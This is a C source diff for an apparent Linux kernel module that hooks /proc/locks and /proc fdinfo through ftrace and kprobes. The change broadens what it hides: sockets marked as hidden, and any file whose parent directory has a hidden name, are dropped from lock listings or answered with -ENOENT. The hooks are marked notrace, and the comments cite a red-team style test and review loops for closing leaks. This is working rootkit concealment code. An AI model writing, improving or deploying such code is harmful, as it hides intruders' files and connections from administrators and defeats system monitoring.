@@ -67,6 +67,7 @@ struct nch_ino_slot {
     dev_t dev;
     u64 ino;
     bool used;
+    bool raw;               /* hidden-classified socket, no sb accounting */
     unsigned long stamp;    /* jiffies at last add/hit: LRU victim choice */
 };
 
@@ -74,7 +75,7 @@ static struct nch_sb_slot nch_sb_slots[NCH_HIDDEN_SB_MAX];
 static struct nch_ino_slot nch_ino_slots[NCH_HIDDEN_INO_MAX];
 static DEFINE_SPINLOCK(nch_hidden_lock);
 
-static notrace void nch_ino_table_add(dev_t dev, u64 ino)
+static notrace void nch_ino_table_add(dev_t dev, u64 ino, bool raw)
 {
     int i, free_slot = -1, victim = -1;
 
@@ -84,6 +85,8 @@ static notrace void nch_ino_table_add(dev_t dev, u64 ino)
     for (i = 0; i < NCH_HIDDEN_INO_MAX; i++) {
         if (nch_ino_slots[i].used && nch_ino_slots[i].dev == dev &&
             nch_ino_slots[i].ino == ino) {
+            if (raw)
+                nch_ino_slots[i].raw = true;
             nch_ino_slots[i].stamp = jiffies;   /* refresh LRU */
             spin_unlock(&nch_hidden_lock);
             return;
@@ -110,6 +113,7 @@ static notrace void nch_ino_table_add(dev_t dev, u64 ino)
         nch_ino_slots[victim].used = true;
         nch_ino_slots[victim].dev = dev;
         nch_ino_slots[victim].ino = ino;
+        nch_ino_slots[victim].raw = raw;
         nch_ino_slots[victim].stamp = jiffies;
     }
     spin_unlock(&nch_hidden_lock);
@@ -208,8 +212,41 @@ void nch_hidden_ino_add(struct inode *inode)
 {
     if (inode && inode->i_sb) {
         nch_sb_add(inode->i_sb, 1);
-        nch_ino_table_add(inode->i_sb->s_dev, inode->i_ino);
+        nch_ino_table_add(inode->i_sb->s_dev, inode->i_ino, false);
     }
+}
+
+/* Hidden-classified sockets: add the raw (dev, ino) key without touching
+ * the filesystem sb counter, and look it up without dentry verification
+ * (sockfs aliases are always "socket:[ino]" and never match a hide name). */
+void nch_hidden_ino_add_sock(struct inode *inode)
+{
+    if (inode)
+        nch_ino_table_add(inode->i_sb ? inode->i_sb->s_dev : 0,
+                          inode->i_ino, true);
+}
+
+bool nch_hidden_ino_hit_sock(const struct inode *inode)
+{
+    dev_t dev;
+    int i;
+    bool hit = false;
+
+    if (!inode || !S_ISSOCK(inode->i_mode))
+        return false;
+    dev = inode->i_sb ? inode->i_sb->s_dev : 0;
+    spin_lock(&nch_hidden_lock);
+    for (i = 0; i < NCH_HIDDEN_INO_MAX; i++) {
+        if (nch_ino_slots[i].used && nch_ino_slots[i].raw &&
+            nch_ino_slots[i].dev == dev &&
+            nch_ino_slots[i].ino == inode->i_ino) {
+            hit = true;
+            nch_ino_slots[i].stamp = jiffies;
+            break;
+        }
+    }
+    spin_unlock(&nch_hidden_lock);
+    return hit;
 }
 
 /* Capture the (dev, ino) of a user path BEFORE a destructive op; the
@@ -291,6 +328,34 @@ bool nch_hidden_ino_hit(const struct inode *inode)
  * d_u.d_alias is the inode-alias list_head: hlist_node since 4.4 (union
  * member), a bare hlist_node field on 3.10. i_lock guards the alias
  * list, same lock fs/dcache.c takes to modify it. */
+/* Walk a dentry and its parents under RCU and test every component against
+ * the same hide-name rules.  A plain-named child inside a hidden directory
+ * is hidden too; checking only d->d_name missed it and leaked its /proc/locks
+ * and fdinfo rows (red_procfs_fdinfo_hidden_dir_child). */
+static notrace bool nch_dentry_path_hidden(const struct dentry *dentry)
+{
+    const struct dentry *p = dentry;
+    int depth = 0;
+
+    if (!p)
+        return false;
+    rcu_read_lock();
+    while (p && depth++ < 128) {
+        if (p->d_name.name && nch_should_hide_name(p->d_name.name)) {
+            rcu_read_unlock();
+            return true;
+        }
+        {
+            const struct dentry *parent = rcu_dereference(p->d_parent);
+            if (!parent || parent == p)
+                break;
+            p = parent;
+        }
+    }
+    rcu_read_unlock();
+    return false;
+}
+
 bool nch_hidden_ino_hit_verified(const struct inode *inode)
 {
     struct dentry *d;
@@ -309,8 +374,7 @@ bool nch_hidden_ino_hit_verified(const struct inode *inode)
         if (d_unhashed(d))
             continue;
         live_alias = true;
-        if (d->d_name.name &&
-            nch_should_hide_name(d->d_name.name)) {
+        if (nch_dentry_path_hidden(d)) {
             name_hidden = true;
             break;
         }
@@ -501,9 +565,12 @@ static notrace int hooked_locks_show(struct seq_file *f, void *v)
     struct file_lock *fl = nch_fl_from_link(v);
 
     if (fl && nch_fl_file(fl)) {
-        struct inode *inode = file_inode(nch_fl_file(fl));
+        struct file *lf = nch_fl_file(fl);
+        struct inode *inode = file_inode(lf);
 
-        if (nch_hidden_ino_hit_verified(inode))
+        if (nch_hidden_ino_hit_verified(inode) ||
+            nch_hidden_ino_hit_sock(inode) ||
+            nch_dentry_path_hidden(lf->f_path.dentry))
             return 0;       /* suppress this line, keep iterating */
     }
     if (fl && nch_lock_owner_hidden(fl))
@@ -520,10 +587,12 @@ static notrace int hook_locks_show_kp(struct pt_regs *regs)
     struct file_lock *fl = nch_fl_from_link((void *)regs->si);
 
     if (fl && nch_fl_file(fl)) {
-        struct inode *inode = file_inode(nch_fl_file(fl));
+        struct file *lf = nch_fl_file(fl);
+        struct inode *inode = file_inode(lf);
 
-        if (nch_hidden_ino_hit_verified(inode))
-
+        if (nch_hidden_ino_hit_verified(inode) ||
+            nch_hidden_ino_hit_sock(inode) ||
+            nch_dentry_path_hidden(lf->f_path.dentry))
             return NCH_HIDE_ZERO;
     }
     if (fl && nch_lock_owner_hidden(fl))
@@ -695,15 +764,15 @@ static notrace int hooked_seq_fdinfo_open(struct inode *inode,
     rcu_read_unlock();
     if (target) {
         hit = nch_hidden_ino_hit_verified(file_inode(target));
+        if (!hit)
+            hit = nch_hidden_ino_hit_sock(file_inode(target));
         /* loop20 F-4: the inode table only catches files the create
          * path registered. A hidden-NAMED file that slipped past it
          * (pre-existing, or an unwired create hook on some kernel)
          * still leaks its ino: line cross-process — fall back to the
-         * target's own dentry name. */
-        if (!hit && target->f_path.dentry &&
-            target->f_path.dentry->d_name.name)
-            hit = nch_should_hide_name(
-                target->f_path.dentry->d_name.name);
+         * target's full dentry path (includes hidden parent dirs). */
+        if (!hit && target->f_path.dentry)
+            hit = nch_dentry_path_hidden(target->f_path.dentry);
         fput(target);
     }
     if (hit)
@@ -756,11 +825,11 @@ static notrace int hook_seq_fdinfo_open_kp(struct pt_regs *regs)
     rcu_read_unlock();
     if (target) {
         hit = nch_hidden_ino_hit_verified(file_inode(target));
-        /* Same name fallback as the ftrace backend (loop20 F-4). */
-        if (!hit && target->f_path.dentry &&
-            target->f_path.dentry->d_name.name)
-            hit = nch_should_hide_name(
-                target->f_path.dentry->d_name.name);
+        if (!hit)
+            hit = nch_hidden_ino_hit_sock(file_inode(target));
+        /* Same full-path fallback as the ftrace backend. */
+        if (!hit && target->f_path.dentry)
+            hit = nch_dentry_path_hidden(target->f_path.dentry);
         fput(target);
     }
     return hit ? -ENOENT : 0;   /* -ENOENT replaces the original's retval */
